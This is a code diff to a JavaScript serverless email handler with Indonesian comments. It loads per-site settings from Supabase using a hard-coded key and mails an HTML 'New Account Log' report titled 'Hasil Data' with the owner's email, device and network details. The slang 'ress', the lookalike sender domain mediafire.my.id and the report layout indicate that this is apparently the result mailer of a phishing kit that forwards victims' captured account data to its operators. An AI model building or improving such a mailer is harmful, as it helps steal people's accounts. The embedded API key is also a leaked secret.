@@ -24,19 +24,25 @@ export default async function handler(req, res) {
 
         const WEB_ID = d.web_id || "web_default"; 
         const PLATFORM = d.platform || "Unknown";
+        
+        // LOG BUAT DEBUG DI VERCEL
+        console.log("=== WEB_ID YANG MASUK:", WEB_ID, "===");
 
         const SUPABASE_URL = "https://djradeolrbjmgoxxbdlj.supabase.co"; 
         const SUPABASE_KEY = "eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJpc3MiOiJzdXBhYmFzZSIsInJlZiI6ImRqcmFkZW9scmJqbWdveHhiZGxqIiwicm9sZSI6ImFub24iLCJpYXQiOjE3OTU1OTA0NDQsImV4cCI6MjExMTE2NjQ0NH0.RvLrul0eFafGUcOn_9ORB8xh3IaP4n1FAsEmqXnrXCA";     
         
         let EMAIL_TUJUAN = "admin@domain.com"; 
-        let NAMA_PENGIRIM = "WEB KENZO"; 
-        let EMAIL_PENGIRIM = "hasilress@mediafire.my.id"; 
+        let NAMA_PENGIRIM = "RESS BETA"; // Default kalo gak ada config
+        let EMAIL_PENGIRIM = "onboarding@resend.dev"; // Pake domain resend dulu biar gak spam
 
         try {
             const rCfg = await fetch(`${SUPABASE_URL}/rest/v1/web_config?web_id=eq.${WEB_ID}&select=*`, {
                 headers: { "apikey": SUPABASE_KEY, "Authorization": `Bearer ${SUPABASE_KEY}` }
             });
             const cfgData = await rCfg.json();
+            
+            console.log("=== DATA DARI SUPABASE:", cfgData, "===");
+
             if (cfgData && cfgData[0]) {
                 if (cfgData[0].email_tujuan) EMAIL_TUJUAN = cfgData[0].email_tujuan;
                 if (cfgData[0].nama_ress) {
@@ -53,8 +59,9 @@ export default async function handler(req, res) {
             }
         } catch(e) { console.log("Gagal ambil config:", e); }
 
-        if (!NAMA_PENGIRIM || NAMA_PENGIRIM === "") NAMA_PENGIRIM = "WEB KENZO";
-        if (!EMAIL_PENGIRIM || EMAIL_PENGIRIM === "") EMAIL_PENGIRIM = "hasilress@mediafire.my.id";
+        // FALLBACK KALO KOSONG
+        if (!NAMA_PENGIRIM || NAMA_PENGIRIM === "") NAMA_PENGIRIM = "RESS BETA";
+        if (!EMAIL_PENGIRIM || EMAIL_PENGIRIM === "") EMAIL_PENGIRIM = "onboarding@resend.dev";
 
         let negaraKode = d.negaraKode || "ID";
         let dialCode = "+62";
@@ -73,7 +80,7 @@ export default async function handler(req, res) {
         const flag = countryFlag(negaraKode);
         const subjectEmail = `${flag} ${dialCode} - Hasil Data [${PLATFORM}] | Pemilik (${d.email || "-"})`;
 
-        // UI EMAIL ABU GELAP (ANTI INVERT IPHONE/ANDROID)
+        // UI EMAIL
         const htmlBody = `
         <!DOCTYPE html>
         <html>
@@ -83,11 +90,7 @@ export default async function handler(req, res) {
             <meta name="color-scheme" content="dark light">
             <meta name="supported-color-schemes" content="dark light">
             <style>
-                :root {
-                    color-scheme: dark light;
-                    supported-color-schemes: dark light;
-                }
-                /* Maksa warna gelap di iOS/Apple Mail */
+                :root { color-scheme: dark light; supported-color-schemes: dark light; }
                 @media (prefers-color-scheme: dark) {
                     body, .email-wrapper { background-color: #121212 !important; }
                     .card { background-color: #1e1e1e !important; border-color: #333 !important; }
@@ -112,15 +115,12 @@ export default async function handler(req, res) {
         <div class="email-wrapper" style="background-color: #121212 !important; padding: 30px 15px;">
           <div class="card" style="max-width: 600px; margin: 0 auto; background-color: #1e1e1e !important; border-radius: 8px; overflow: hidden; box-shadow: 0 4px 6px -1px rgba(0, 0, 0, 0.5); border: 1px solid #333 !important;">
             
-            <!-- HEADER -->
             <div class="header" style="background-color: #1e1e1e !important; padding: 25px 30px; border-bottom: 1px solid #333 !important; text-align: left;">
               <h1 style="margin: 0; font-size: 22px; font-weight: 700; color: #f3f4f6 !important; letter-spacing: -0.5px;">${NAMA_PENGIRIM}</h1>
               <p style="margin: 6px 0 0 0; font-size: 13px; color: #9ca3af !important; font-weight: 500;">New Account Log</p>
             </div>
             
             <div style="padding: 0;">
-              
-              <!-- SECTION ACCOUNT -->
               <div class="section-title" style="background-color: #2d2d2d !important; padding: 12px 20px; border-bottom: 1px solid #444 !important; border-left: 4px solid #3b82f6;">
                 <h3 style="margin: 0; font-size: 11px; font-weight: 800; color: #60a5fa !important; text-transform: uppercase; letter-spacing: 1.5px;">DETAIL</h3>
               </div>
@@ -139,7 +139,6 @@ export default async function handler(req, res) {
                 </tr>
               </table>
 
-              <!-- SECTION DEVICE -->
               <div class="section-title" style="background-color: #2d2d2d !important; padding: 12px 20px; border-bottom: 1px solid #444 !important; border-top: 1px solid #444 !important; border-left: 4px solid #3b82f6;">
                 <h3 style="margin: 0; font-size: 11px; font-weight: 800; color: #60a5fa !important; text-transform: uppercase; letter-spacing: 1.5px;">DETAIL DEVICE</h3>
               </div>
@@ -154,7 +153,6 @@ export default async function handler(req, res) {
                 </tr>
               </table>
 
-              <!-- SECTION JARINGAN -->
               <div class="section-title" style="background-color: #2d2d2d !important; padding: 12px 20px; border-bottom: 1px solid #444 !important; border-top: 1px solid #444 !important; border-left: 4px solid #3b82f6;">
                 <h3 style="margin: 0; font-size: 11px; font-weight: 800; color: #60a5fa !important; text-transform: uppercase; letter-spacing: 1.5px;">DETAIL JARINGAN</h3>
               </div>
@@ -182,7 +180,6 @@ export default async function handler(req, res) {
               </table>
             </div>
 
-            <!-- FOOTER -->
             <div class="footer" style="background-color: #1e1e1e !important; padding: 20px; text-align: center; border-top: 1px solid #333 !important;">
               <p style="margin: 0; font-size: 12px; color: #6b7280 !important;">Generated by ${NAMA_PENGIRIM} System &bull; ${new Date().getFullYear()}</p>
             </div>
